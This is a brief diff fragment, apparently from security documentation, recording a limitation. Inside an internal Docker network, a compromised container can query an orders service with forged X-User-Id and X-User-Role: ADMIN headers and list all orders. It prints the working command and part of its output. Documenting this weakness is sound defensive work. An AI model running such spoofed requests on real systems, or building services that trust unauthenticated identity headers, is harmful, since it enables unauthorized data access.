@@ -1,0 +1,4 @@
+# Limitación: dentro de la red "services" un contenedor comprometido puede llamar a otro servicio
+# con encabezados de identidad falsos (la segmentación no autentica a los servicios).
+$ docker compose exec -T image-provider node -e 'fetch("http://orders-service:8002/graphql", {method: "POST", headers: {"Content-Type": "application/json", "X-User-Id": "1", "X-User-Role": "ADMIN"}, body: JSON.stringify({query: "{ allOrders { id total } }"})}).then(r => r.text()).then(console.log)'
+{"data":{"allOrders":[{"id":"6b0ccdbd05e8e00e84de8673","total":4800},{"id":"6b0ccdb005e8e00e84de8672","total":4800},{"id":"6b0ccd0bad43822af ...
